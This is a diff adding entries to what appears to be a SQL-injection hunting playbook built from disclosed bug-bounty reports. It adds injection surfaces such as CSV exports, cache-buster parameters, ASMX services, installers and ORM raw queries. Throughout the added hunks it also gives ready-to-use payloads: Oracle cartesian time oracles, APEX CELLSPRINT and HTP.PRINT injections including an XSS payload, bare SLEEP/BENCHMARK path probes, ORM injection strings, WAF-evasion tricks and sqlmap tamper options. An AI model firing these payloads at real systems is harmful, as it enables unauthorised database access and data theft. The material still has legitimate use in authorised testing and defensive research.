@@ -79,6 +79,12 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
 - **DWR (Direct Web Remoting) endpoints** — Java apps expose `/dwr/exec/ClassName.method?callCount=1&c0-param0=string:1` typed-parameter calls; the `c0-param0` value is user input passed to the remote method with no layer between it and the SQL. The `string:1` type prefix is the tell. Mark `c0-param0` with an asterisk for sqlmap (`...c0-param0=string:1*`).
 - **Oracle APEX `/pls/apex/f?` endpoints** — the APEX `f` procedure passes a user-controlled value as bind `:1` used in arbitrary SQL. Unauthenticated `GET /pls/apex/f?<value>` — a `)` closes the call, `;` enables stacked PL/SQL, and `OWA_UTIL.CELLSPRINT(:1)` prints subquery output into the page (Informatica ×2). Signature: `f?');PROC(:1);--=SELECT...`. Always probe alternate ports/hosts with the same path — APEX bind injection ships unpatched across a fleet.
 - **Request-logging machinery** — 404 error loggers, referrer/visitor trackers that persist the raw URL path, IP, host, or `Referer` into a log table via string concatenation. A 404 page printing `INSERT INTO ... VALUES (...)` is a dead giveaway; the payload lands in the DB through a URL nobody sanitizes (MODx `error_404_logger`). Test URL paths, IP headers, and `Referer` on every logging endpoint.
+- **Export/CSV/report-download endpoints** — a `.../something' or'1'=='1...youtube_stats.csv` injection toggles *which rows get exported into the served file* — the oracle is the diff of the downloaded export (row-set present vs absent), not the page (Khan Academy). Fuzz `.csv`/`.xlsx`/report-download paths, not just HTML pages.
+- **Cache-buster `?v=` asset params** — `GET /assets/icons/?v=9wr1emhXD568%3B'%20UNION%20SELECT%208,table_name,'vega'%20FROM%20information_schema.tables%20WHERE%20table_name%20like'%25` — version/cache-buster params are ignored by scanners AND devs, yet land in SQL. `;'` terminates then quotes; `%25`→`%` is a LIKE wildcard. (legalrobot)
+- **ASP.NET ASMX/`.asmx` web-service methods** — `/_vti_bin/RatingsCalculator/RatingsCalculator.asmx/CalculateRatings` with a JSON body is as injectable as any `.aspx` (SharePoint). The JSON response doubles as a **tri-state blind oracle**: `{"d":"3"}` (true) vs `{"d":""}` (false) vs error-JSON (syntax) — three distinguishable states, no timing, no page reflection.
+- **WordPress shortcode-content vectors** — unauth `admin-ajax.php` preview params (`action=frm_forms_preview&after_html=...`) render user-supplied **shortcode content** whose `order=...`/`limit=...` attributes feed ORDER BY/LIMIT SQL (Formidable Pro). Treat `before_html`/`after_html`/shortcode-rendering params as SQLi conduits.
+- **Installer / database-config fields** — the app's own setup wizard (`Database name`/`host`/`prefix` inputs) splices config into raw SQL at install time (ImpressCMS). The surface is reachable pre-auth and often re-runnable after deploy.
+- **`queryRaw`/ORM-raw error signature** — a 500 body `"code":"P2010"` + `Invalid prisma.queryRaw() invocation` + `Raw query failed. Code: 1105. Message: XPATH syntax error` identifies the sink AND the DB (1105 = MySQL) in one error. Hunt for this signature in `Prisma`, not just the sink names.
 
 ---
 
@@ -292,8 +298,20 @@ curl -H "X-Forwarded-For: '" https://target/
 -- Oracle quote-parity oracle (non-destructive proof, no sleep needed):
 app_id='   → ORA-01756: quoted string not properly terminated
 app_id=''  → ORA-01722: invalid number   (odd/even apostrophe parity)
+-- Oracle heavy-query time oracle (no error channel): cartesian cross-join forces work
+' AND 4917=(SELECT COUNT(*) FROM ALL_USERS T1,ALL_USERS T2,ALL_USERS T3,ALL_USERS T4,ALL_USERS T5)--
+-- Oracle error-based hash oracle: DBMS_UTILITY.SQLID_TO_SQLHASH reflects in error
+-- Oracle USERENV attribute leak: SYS_CONTEXT('USERENV','IP_ADDRESS',15) exposes DB-server internal IP
 -- HSQLDB (Java embedded DB): needs long sleeps + high risk; sqlmap default level misses it
 --   --dbms=HSQLDB --level=5 --risk=3 --tamper=between,bluecoat --time-sec=65 --no-cast
+```
+*Charset/blacklist-limited probes* (classic ASP when `=` and spaces are filtered):
+```sql
+-- substitute '=' with '!=' in boolean conditions
+usr='/**/or/**/lastName!='
+-- column-validity status oracle: 302 (valid column) vs 500 (invalid column name) — differential keyed on column-name validity, not content
+IN (select CASE WHEN (SELECT count(*) FROM accounts)=N THEN 'a' ELSE <badcol> END)
+-- generic path-segment quote-parity (no reflection needed): '/x' → 500 vs '/x" ' → 404
 ```
 *Out-of-band exfiltration (blind with no visible oracle):*
 ```sql
@@ -312,6 +330,8 @@ app_id=''  → ORA-01722: invalid number   (odd/even apostrophe parity)
 .limit('1; drop table users')    -- npm `sql` builder
 -- sort-direction param with stacked subquery
 fSearchDefaultSortDirection=desc,(select*from(select(sleep(30)))a)
+-- OFFSET row-shift oracle (non-destructive, no sleep/error): altering OFFSET moves *which record* is returned
+--   POST rnum=... — concatenation proven by the returned-row identity changing
 ```
 
 *Oracle APEX bind-injection primitive* — the `f` procedure hands user input to bind `:1` in arbitrary SQL; `)` closes the call, `;` enables stacked PL/SQL, `OWA_UTIL.CELLSPRINT` prints subquery rows into the page. Detection is a quote-parity on the path value (`f?1'=1` 500 vs `f?1''=1` 404):
@@ -319,6 +339,14 @@ fSearchDefaultSortDirection=desc,(select*from(select(sleep(30)))a)
 -- GET /pls/apex/f?);OWA_UTIL.CELLSPRINT(:1);--=SELECT+banner+FROM+v$version
 -- GET /pls/apex/f?);OWA_UTIL.CELLSPRINT(:1);--=SELECT+USERNAME+FROM+ALL_USERS
 -- GET /pls/apex/f?);OWA_UTIL.CELLSPRINT(:1);--=select+SYS_CONTEXT('USERENV','HOST',15) FROM dual
+-- second weapon: HTP.PRINT(:1) emits raw HTML → pure reflected XSS through the SQL bind
+-- GET /pls/apex/f?);HTP.PRINT(:1);--=<svg/onload=prompt('XSS via sql injection')>
+```
+
+*Bare path-append time probes* — for numeric path segments, appending a function with **no quote, no comment, no operator** makes the DB evaluate it inline (`693/sleep(10)` → div-by-zero delay); the minimal probe a dev never expects:
+```sql
+https://target/tiles1600/693/sleep(10)           -- MySQL implicit-arithmetic SLEEP
+https://target/zoom-image/BENCHMARK(10000000,SHA1(1))   -- comment-free BENCHMARK variant
 ```
 
 *ORM / framework alias-identifier injection* (Django `Q` connector, alias keys, TypeORM object keys, PDO placeholder keys):
@@ -331,8 +359,14 @@ user_data = "author_join2\""
 user_data = "$a$,$b$,$c$,(1)from(select(1)id,(pg_read_file($$/etc/passwd$$))title,...)filtered_relation_book"
 # TypeORM object-key column injection
 where["age=25 OR 25="] = 25
+# TypeORM ≤0.2.14 escapeQueryWithParameters: function-valued parameter invoked unescaped
+{name: () => "-1 or firstName=0x54696d6265722033"}
 # PDO placeholder-key injection (Drupal CVE-2014-3704)
 array(':name'=>array('test) -- ' => 'user1','test' => 'user2'))
+# JS ORM SELECT-column-list splice: attacker reaches the fields.join(",") list, not just ORDER BY
+model.getAll(["ckey","cvalue from test where 1=0 union all select 0,'sqli','sqli'#"])
+# JS ORM multi-row INSERT VALUES continuation (ballot-stuffing write primitive)
+"Oranges\",\"0\",\"0\",\"1\",\"0\",\"0\",\"0\",\"0\",\"\",\"0\")'+',(123,\"Oranges\",... )'.repeat(10)+'#'
 ```
 
 *NoSQL / object operator injection* — the `$regex` blind-exfil primitive:
@@ -378,6 +412,14 @@ array(':name'=>array('test) -- ' => 'user1','test' => 'user2'))
 15. **WAF bypass via dialect mismatch** — signature-based rules (e.g., AWS ManagedRulesSQLiRuleSet) normalize SQL differently than the DB parser; boolean/arithmetic mutations (`||`, `&&`, `<=>`, `1-1`, `IFNULL`), versioned comments (`/*!50000union*/`), and cross-dialect payloads (MySQL comments against MSSQL) sail through. WAFs are bypassed at the grammar level, not just the encoding level.
 
 16. **Third-party and supply-chain sinks** — analytics beacons (agilecrm `addstats`), WordPress/CMS plugins, and npm libraries that build SQL via string concat (`query-mysql`, `sql`, `typeorm` escape short-circuits, `untitled-model`) ship injectable queries into every app that uses them.
+
+17. **Framework-specific escaping gaps** — two concrete mechanisms: WordPress `$wpdb->prepare()` treats an array first-arg as the args list (bypassing the rest) and its `%s` auto-quoting is naive when the quoted value is user-controlled mid-query (bbpress anonymous posting, WP core `delete_metadata`); and PHP `addslashes()` escapes `' " \ NUL` but **not backtick** — so `\`vuln\`` survives and runs as a MySQL identifier/backtick-query (ImpressCMS installer `Database name` field → stacked `create database`). Audit the framework's actual escaping surface, not its docs.
+
+18. **Whitespace-tokenizing search backends** — a search that splits terms on whitespace forces comment-whitespace payloads to stay one token: `/**/AND/**/'1%'='1` vs `/**/AND/**/'1%'='0` → results present vs absent; the `%` inside the literal doubles as a LIKE wildcard (HackerOne CVE Discovery Search). Presence/absence of results is the oracle.
+
+19. **Escaping/masking that hides real exposure** — `wp_magic_quotes()` globally escapes GET/POST/COOKIE, so an otherwise-injectable WP plugin "fails" in production. If a WP SQLi theoretically works but doesn't fire, check whether a theme/plugin resets magic quotes; and hunt `explode(',', $param)` + loop-`UNION` constructions (multi_layer_map_list). A negative probe here is a masking artifact, not a false negative.
+
+20. **Error-to-source reconstruction** — pairing two distinct error outputs from the same param (`crs_id=%0a` → "Error converting data type varchar to numeric" vs `crs_id=0` → "BOF or EOF") can reconstruct the surrounding source lines incl. the inline `SELECT ... WHERE X =` and the input-fetch call. Also use the 4-way triage differential: 200 render / TCP-reset (WAF blocked `ORDER BY`) / unhandled exception / "Invalid name parameter" echo — it distinguishes WAF-vs-app filtering in one shot.
 
 ---
 
@@ -554,9 +596,9 @@ The following real, verified bug-bounty / CVE / coordinated-disclosure cases ext
     - Root cause: Django emitted unquoted column aliases derived from user-supplied JSONField key strings; assumed alias values were always developer-controlled
     - Year: 2024 — CVSS 9.8, reported by Eyal Gabay (EyalSec) through Django's HackerOne program → IBB award
 
-12. **Mozilla — Boolean-based blind SQLi on `mozilla.social` invite endpoint** (H1 #2209130)
-    - Subclass: boolean-based blind SQLi on an authentication-adjacent endpoint
-    - Payload: `POST /invite {"code":"abc' AND (SELECT COUNT(*) FROM information_schema.tables)>0--"}` — boolean differentiation between "invalid code" and "code accepted, redirect issued" allowed schema/table enumeration on the OIDC proxy Postgres backend
+12. **Mozilla — Blind SQLi on `mozilla.social` invite endpoint** (H1 #2209130)
+    - Subclass: blind SQLi on an authentication-adjacent endpoint
+    - Payload: `POST /invite {"invite_code":"xxx');(SELECT 4564 FROM PG_SLEEP(5))--"}` — close-paren + subselect stack on the OIDC proxy's Postgres backend; boolean/time differential between "invalid code" and "code accepted, redirect issued"
     - Root cause: invite-code lookup built a raw SQL string against the proxy's Postgres DB; developers assumed the code was short/opaque and skipped parameter binding
     - Year: 2023 — Mozilla H1 bounty (amount redacted in disclosure)
 
@@ -667,6 +709,61 @@ The following real, verified bug-bounty / CVE / coordinated-disclosure cases ext
     - Subclass: NoSQLi chain (pre-auth `$regex` token oracle → authenticated history read)
     - Payload: `livechat:loginByToken` with `token={"$regex":"^..."}` to leak a visitor token character-by-character, then replay `livechat:loadHistory` with the known token to read livechat message history
     - Lesson: two "low-severity" NoSQLi on separate methods chain into a full data leak; always map `$regex` oracle + state-replay pairs. Year: 2024 (same family as #1130721/#1130874).
+
+34. **Khan Academy — CSV-export download endpoint as boolean-differential oracle** (H1 #319279)
+    - Subclass: export-file boolean oracle (row-set inside a served file)
+    - Payload: `GET /translations/videos/en' or'1'=='1_youtube_stats.csv` — the boolean toggles *which rows the CSV export contains* (`'1'=='1` all, `'1'=='0` subset); the oracle is the diff of the downloaded file, not the page
+    - Lesson: fuzz `.csv`/`.xlsx`/report-download paths — the exported row-set is an SQLi channel scanners miss. Year: 2019.
+
+35. **uzbey — bare `/sleep(N)` path-append (zero-quote/comment/operator)** (H1 #17225, sibling #17227 BENCHMARK)
+    - Subclass: minimal-probe time-based (implicit arithmetic)
+    - Payload: `GET /tiles1600/693/sleep(10)` — appending a bare function to a numeric path id makes MySQL evaluate `693/sleep(10)` (implicit div-by-zero delay); `GET /zoom-image/BENCHMARK(10000000,SHA1(1))` → 8-10s. No `'`, no `;`, no comment.
+    - Lesson: the minimal probe a dev never expects — comment-free, quote-free path-append SLEEP/BENCHMARK. Year: 2016.
+
+36. **US DoD — DWR `/dwr/exec/` typed-param Oracle time/error injection** (H1 #214798)
+    - Subclass: DWR remoting → Oracle; heavy-query + error-based oracles
+    - Payload: `.../dwr/exec/EndUserSvc.validateCageCode?...&c0-param0=string:1*` — `' AND 4917=(SELECT COUNT(*) FROM ALL_USERS T1..T5)--` cartesian heavy-query time oracle; `DBMS_UTILITY.SQLID_TO_SQLHASH` error oracle
+    - Lesson: Oracle cartesian cross-joins force measurable work when no error/time channel is otherwise available. Year: 2017.
+
+37. **US DoD — `courses.aspx` error-to-source reconstruction + WAF-vs-app differential** (H1 #227102)
+    - Subclass: error-based (two-error reconstruction)
+    - Payload: `crs_id=%0a` → "Error converting data type varchar to numeric" vs `crs_id=0` → "BOF or EOF" — pairing the two outputs reconstructs 7 lines of C# incl. the inline `SELECT ... WHERE CRS_ID =`; 4-way triage (200 / TCP-reset-WAF / unhandled / invalid-param) separates WAF from app filtering
+    - Lesson: pair error outputs to rebuild source; status-code + connection-reset differential fingerprints the filter layer. Year: 2017.
+
+38. **US DoD — classic-ASP charset-limited `=`→`!=` + column-validity status oracle** (H1 #982202)
+    - Subclass: boolean blind under space/`=` blacklist
+    - Payload: `usr='/**/or/**/lastName!='` (`!=` substitutes for `=`); `IN (select CASE WHEN (SELECT count(*) FROM accounts)=N THEN 'a' ELSE <badcol> END)` flips 302 (valid column) vs 500 (invalid column name)
+    - Lesson: when `=` and spaces are filtered, `!=` survives; a status-code oracle keyed on column-name *validity* works with no content reflection. Year: 2018.
+
+39. **ImpressCMS — installer `Database name` field, addslashes-backtick gap** (H1 #983710)
+    - Subclass: install-phase config-field SQLi; PHP escaping gap
+    - Payload: `Database name` = `` `vuln` `` → `addslashes()` escapes `' " \ NUL` but **not backtick** → `CREATE DATABASE \`vuln\`` (stacked DDL)
+    - Lesson: audit escaping gaps field-by-field (addslashes misses backtick); installer/config inputs are pre-auth, re-runnable, and land in raw SQL. Year: 2019.
+
+40. **Gratipay — generic path-segment quote-parity** (H1 #81701)
+    - Subclass: pre-scan signal (no reflection, no sleep)
+    - Payload: `GET /on/twitter/'` → 500 vs `GET /on/twitter/"` → 404 — a quote vs double-quote status differential on an arbitrary path segment confirms a DB backend cheaply
+    - Lesson: extend quote-parity beyond APEX to any path segment as a fast pre-scan. Year: 2013.
+
+41. **SQLi in REST upsert as a DB-write/row-planting primitive** (H1 #1044716)
+    - Subclass: boolean injection in an idempotent upsert body (data integrity)
+    - Payload: JSON `salesLeadId` in a PUT/upsert — injecting the WHERE of an upsert seeds attacker-controlled rows into the DB
+    - Lesson: write-side SQLi (rows written) is a distinct impact framing from read-side; test REST upsert bodies, not just GET reads. Year: 2016.
+
+42. **Formidable Pro — WP shortcode-content SQLi + comma-mangling repair** (H1 #273946)
+    - Subclass: shortcode-as-vector ORDER BY injection; sqlmap comma-repair
+    - Payload: `action=frm_forms_preview&after_html=...[display-frm-data id=835 order_by=id limit=1 order=zzz]...` (unauth `admin-ajax.php`); plugin rewrites every `,`→`,it.id`, defeated with sqlmap `--eval 'true=true.replace(",",",-it.id%2b")' --tamper commalesslimit`
+    - Lesson: shortcode-rendering params are SQLi conduits; a plugin that mangles `,` is repairable at the sqlmap eval/tamper level. Year: 2021.
+
+43. **Django JSONField `HasKey` lhs-slot SQLi on Oracle (CVE-2024-53908)** (H1 #2882887)
+    - Subclass: ORM lookup-key/lhs injection (distinct from the `values()` alias bug)
+    - Payload: untrusted **lhs** value into `django.db.models.fields.json.HasKey` → SQLi on Oracle; the `__`-path is safe, the direct `HasKey(lhs=user_input)` slot is not
+    - Lesson: the 4th Django variant — Q `_connector`, FilteredRelation alias, `values()` alias, and now `HasKey` lhs. Year: 2024.
+
+44. **JS ORM SELECT-column-list splice + TypeORM function-callback param + INSERT continuation** (H1 #506644 `@azhou/basemodel`, #506654 TypeORM, #508346 `increments`)
+    - Subclass: JS-ORM escape short-circuits (three distinct primitives)
+    - Payload: `model.getAll(["ckey","cvalue from test where 1=0 union all select 0,'sqli','sqli'#"])` (fields.join splice); `{name: () => "-1 or firstName=0x..."}` (TypeORM ≤0.2.14 invokes function-valued params unescaped); `'Oranges","0",...")'+',(123,"Oranges",...)'.repeat(10)+'#'` (multi-row INSERT VALUES continuation / ballot-stuffing)
+    - Lesson: JS ORMs have more escape surface than object keys — function-callback params, column-list joins, and VALUES continuations all short-circuit. Year: 2018.
 
 ---
 
